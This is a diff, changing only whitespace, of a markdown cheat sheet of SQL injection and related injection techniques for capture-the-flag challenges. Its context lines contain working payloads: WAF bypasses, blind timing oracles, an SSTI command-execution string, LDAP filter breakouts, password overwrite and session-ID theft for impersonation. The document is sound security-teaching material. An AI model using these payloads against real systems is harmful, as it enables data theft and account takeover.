@@ -4,7 +4,6 @@ Comprehensive SQL injection techniques for challenges. For other server-side att
 
 ## Table of Contents
 
-
 - [Backslash Escape Quote Bypass](#backslash-escape-quote-bypass)
 - [Hex Encoding for Quote Bypass](#hex-encoding-for-quote-bypass)
 - [Second-Order SQL Injection](#second-order-sql-injection)
@@ -122,6 +121,7 @@ curl -X POST http://target/login -d 'login=admin&password=attacker123'
 ## SQLi to SSTI Chain
 
 When SQLi result gets rendered in a template:
+
 ```python
 payload = "{{self.__init__.__globals__.__builtins__.__import__('os').popen('/readflag').read()}}"
 hex_payload = '0x' + payload.encode().hex()
@@ -138,6 +138,7 @@ SELECT substring(info, 315, 579) FROM information_schema.processList WHERE id=co
 ## WAF Bypass via XML Entity Encoding
 
 When SQL keywords (`UNION`, `SELECT`) are blocked by a WAF, encode them as XML hex character references. The XML parser decodes entities before the SQL engine processes the query:
+
 ```xml
 <storeId>
   1 &#x55;&#x4e;&#x49;&#x4f;&#x4e; &#x53;&#x45;&#x4c;&#x45;&#x43;&#x54; username &#x46;&#x52;&#x4f;&#x4d; users
@@ -149,7 +150,7 @@ This decodes to `1 UNION SELECT username FROM users` after XML processing.
 **Encoding reference:**
 
 | Keyword | XML Hex Entities |
-| -|-|
+| - | - |
 | UNION | `&#x55;&#x4e;&#x49;&#x4f;&#x4e;` |
 | SELECT | `&#x53;&#x45;&#x4c;&#x45;&#x43;&#x54;` |
 | FROM | `&#x46;&#x52;&#x4f;&#x4d;` |
@@ -164,6 +165,7 @@ This decodes to `1 UNION SELECT username FROM users` after XML processing.
 **Pattern:** Application extracts EXIF metadata from uploaded images (e.g., Comment, Artist, Description, Copyright) and inserts the values into SQL queries without sanitization. SQL payloads embedded in EXIF fields bypass WAFs that only inspect HTTP request bodies and URL parameters.
 
 **Injecting SQL into EXIF fields:**
+
 ```bash
 # Set EXIF Comment field to SQL payload
 exiftool -Comment="' UNION SELECT password FROM users-" image.jpg
@@ -252,6 +254,7 @@ case when @wurst is null then @wurst:=2 else @wurst:=@wurst-1 end
 ```
 
 **Example scenario:**
+
 ```sql
 - Application runs two queries with the same injected parameter:
 - Query 1: SELECT * FROM users WHERE role = [INJECTION]
@@ -325,7 +328,6 @@ for _ in range(100):
 
 **Key insight:** `information_schema.processlist.INFO` exposes the full SQL text of all currently running queries on the MySQL server. By racing an injection query against a concurrent application query that references secrets, those secrets can be captured from the process list. This extends the existing `information_schema.processList` trick by adding a timing/race component to capture transient queries that contain secrets (encryption keys, passwords) only visible during execution.
 
-
 ## SQL BETWEEN Operator Tautology Bypass
 
 **Pattern:** When a WAF blocks comparison operators (`=`, `<`, `>`) and numeric literals, use `id BETWEEN id AND id` as a tautology. Both bounds are column references (not filtered literals), and the expression is always true since a value is always between itself and itself.
@@ -359,13 +361,13 @@ def sqli_between(position, low_char, high_char):
 ```
 
 **Combining with schema enumeration when `information_schema` is blocked:**
+
 ```sql
 - PROCEDURE ANALYSE() as alternative (see next technique)
 SELECT * FROM users WHERE id BETWEEN id AND id PROCEDURE ANALYSE()
 ```
 
 **Key insight:** SQL `BETWEEN col AND col` with the same column as both bounds is semantically a tautology but syntactically avoids digit and comparison operator signatures. Combine with string column references for blind extraction when numeric literals and `=`/`<`/`>` are filtered.
-
 
 ## Host Header SQL Injection with PROCEDURE ANALYSE()
 
@@ -403,6 +405,7 @@ print(result)
 ```
 
 **PROCEDURE ANALYSE() output structure:**
+
 ```sql
 - Returns rows like:
 - Field_name: database.table.column
@@ -412,6 +415,7 @@ print(result)
 ```
 
 **Other Host header injection vectors:**
+
 ```text
 X-Forwarded-For      # logged to DB as client IP
 X-Real-IP            # same
@@ -420,7 +424,6 @@ Referer              # logged for referral tracking
 ```
 
 **Key insight:** `PROCEDURE ANALYSE()` is a MySQL-specific alternative to `information_schema` for schema enumeration — it analyzes the result set and returns column metadata. Host header injection is often overlooked by WAFs and developers because it's not a typical user input field, yet it frequently flows into SQL queries for logging, virtual hosting, or analytics.
-
 
 ## SQLite Blind SQLi via randomblob() Timing
 
@@ -459,7 +462,6 @@ for pos in range(32):
 
 **Key insight:** `randomblob()` generates random data proportional to the argument size, creating measurable delays. This is the SQLite equivalent of MySQL's `SLEEP()` or PostgreSQL's `pg_sleep()`. Adjust the argument (e.g., `300000000`) based on server performance to get a reliable timing difference. Other SQLite delay alternatives include `zeroblob()` and recursive CTEs, but `randomblob()` is the most reliable.
 
-
 ## vsprintf Double-Prepare Format String SQLi
 
 **Pattern:** When user input passes through `vsprintf()` twice (once for formatting, once for query building), format specifiers like `%1$c` in the first pass produce characters that bypass string-level escaping. The integer `39` converts to ASCII `'` (single quote) via `%c`, defeating `mysqli_real_escape_string`.
@@ -494,7 +496,6 @@ r = requests.post("http://target/login", data={
 ```
 
 **Key insight:** `%c` in `vsprintf` converts an integer to a character, bypassing string-level escaping. If user input passes through `vsprintf` twice (once for formatting, once for query building), format specifiers in the first input become SQL injection vectors in the second pass. The key trick is sending `39` as one parameter (ASCII code for single quote) and `%1$c` as another to reference that parameter as a character. Look for PHP code that chains `sprintf`/`vsprintf` with query construction.
-
 
 ### SQL INSERT ON DUPLICATE KEY UPDATE Password Overwrite
 
@@ -532,7 +533,6 @@ print(r.text)
 ```
 
 **Key insight:** MySQL's `ON DUPLICATE KEY UPDATE` clause in INSERT statements can modify existing rows when a UNIQUE constraint conflicts, enabling password overwrite without SELECT privileges. This is particularly useful when the database user has INSERT but not SELECT permissions, making traditional UNION-based extraction impossible. Look for registration or user creation endpoints with injectable INSERT queries.
-
 
 ### MySQL innodb_table_stats as information_schema Alternative
 
@@ -576,6 +576,7 @@ print(f"Tables: {tables}")
 ```
 
 **Other WAF-bypass metadata sources:**
+
 ```sql
 - mysql.innodb_table_stats: database_name, table_name
 - mysql.innodb_index_stats: database_name, table_name, index_name
@@ -584,7 +585,6 @@ print(f"Tables: {tables}")
 ```
 
 **Key insight:** `mysql.innodb_table_stats` contains `database_name` and `table_name` columns, providing an alternative metadata source when `information_schema` access is filtered by WAF rules. Unlike `information_schema`, it only tracks InnoDB tables (not column names), so combine with error-based or blind techniques to discover column names after finding tables.
-
 
 ## SQLi Inline Comment Multi-Field Split
 
@@ -614,7 +614,6 @@ r = requests.post("http://target/login", data={
 
 **Key insight:** MySQL `/*... */` comments span across string delimiters and field boundaries when the filter runs before interpolation, not after. Any validator that checks one field at a time misses the full injected string. When a blocklist hits the username regex but the password field is rendered into the same query, split payloads across both inputs.
 
-
 ## PHP Full-Width Dollar Regex Anchor Bypass
 
 **Pattern:** PHP regex `/^\d+＄/` uses the Unicode full-width dollar sign (`＄`, U+FF04) instead of ASCII `$`. PCRE treats the full-width character as a literal, so there is no end-of-string anchor and the match succeeds even with trailing garbage.
@@ -632,7 +631,6 @@ curl "http://target/?key2=1337%EF%BC%84$(python3 -c 'print("a"*50)')"
 ```
 
 **Key insight:** Always compare regex special characters by codepoint, not by appearance. Unicode look-alikes of `$`, `^`, `.`, `[`, `]`, `*`, `+`, `?`, `(`, `)` are literals in PCRE and silently downgrade the pattern. Check every anchor in a filter with `hexdump -C` before trusting it.
-
 
 ## MySQL REGEXP Byte-by-Byte Oracle + Backtick Comment Bypass
 
@@ -667,7 +665,6 @@ while True:
 
 **Key insight:** `REGEXP` is rarely on a WAF keyword list and supports anchors (`^`, `$`) and character classes, giving a full byte-by-byte oracle without `AND`, `IF`, or `SUBSTRING`. Backticked column references bypass space stripping because `/**/` comments separate tokens without spaces. Null bytes after the payload truncate the SQL string early in MySQL clients that still honor embedded NULs.
 
-
 ## LDAP Filter Breakout with Wildcard Injection
 
 **Pattern:** An LDAP search filter `(&(GivenName=<input>)(!(GivenName=Flag)))` interpolates user input without escaping parentheses or wildcards. Inject `*))(|(uid=*` to close the first clause, open a disjunction, and match every entry — including the blocked `Flag` account.
@@ -692,7 +689,6 @@ print(r.text)
 
 **Key insight:** LDAP filters use a prefix-notation boolean tree: `&` / `|` / `!` followed by parenthesised children. Unescaped user input that contains `)`, `(`, `*`, or `\` lets the attacker rebalance that tree. Common payloads: `*)(uid=*` (OR wildcard), `*))(&(1=1)` (force true), `foo)(|(password=*)`  (enumerate records). Escape with `\28`, `\29`, `\2a`, `\5c` on the server side.
 
-
 ## PHP parse_str() Variable Injection
 
 **Pattern:** PHP's `parse_str($str)` — called without a result array — writes every key in the query string as a local variable in the current scope. Attacker-controlled keys overwrite authentication variables such as `$hashed_password` that the script compares against a precomputed hash.
@@ -713,7 +709,6 @@ curl "http://target/auth.php?action=auth&password=anything&hashed_password=$(php
 
 **Key insight:** `parse_str()` and `extract()` are register_globals-style primitives: any parameter sent by the client becomes a PHP variable that might shadow logic the developer assumed was local. The fix is always the two-argument form. When auditing PHP, grep for `parse_str\(\s*\$[^,]*\)` with no comma.
 
-
 ## ExpressionEngine FileManager ORDER BY Sort-Key SQLi
 
 **Pattern:** ExpressionEngine's file-manager endpoint takes a `tbl_sort` array from the client and passes each `[column, direction]` pair directly to `$db->order_by($key, $val)`. Column names are concatenated into SQL with no allowlist, so the attacker controls an `ORDER BY` expression.
@@ -725,7 +720,6 @@ POST /cp/tbl_sort[0][]=(select if(substr(user_password,1,1)='a',sleep(5),0) from
 Use `sleep()` / `benchmark()` inside the sort expression to run a blind timing oracle on the admin password hash.
 
 **Key insight:** Any ORM that lets the client pick sort columns must allowlist them. The attack is particularly nasty because `ORDER BY` subqueries are rarely caught by WAFs that focus on `SELECT`/`UNION` keywords.
-
 
 ## SQLite UNION via X-Forwarded-For with PHPSESSID Oracle
 
@@ -742,10 +736,10 @@ curl -i http://target/ -H "X-Forwarded-For: x' union select null,null,null,sql f
 curl -i http://target/ -H "X-Forwarded-For: x' union select null,null,null,session_id from sessions where user_id=5 and '1'='1"
 # -> Set-Cookie: PHPSESSID=<leaked value>
 ```
+
 Pad with `null` columns until the UNION fits; place the target expression in the column whose value is reflected in the cookie. Reuse the leaked `session_id` as your own `PHPSESSID` to impersonate the target user.
 
 **Key insight:** Session-ID generation logic often includes unsanitized HTTP headers (`X-Forwarded-For`, `Client-IP`, `True-Client-IP`). The reflected row becomes a free oracle: no error-based or time-based inference required. SQLite-specific UNION uses `null` padding and `sqlite_master(type,name,tbl_name,sql)` for schema enumeration (no `information_schema`).
-
 
 ## Quote-Adjacent UNION Keyword Filter Bypass
 
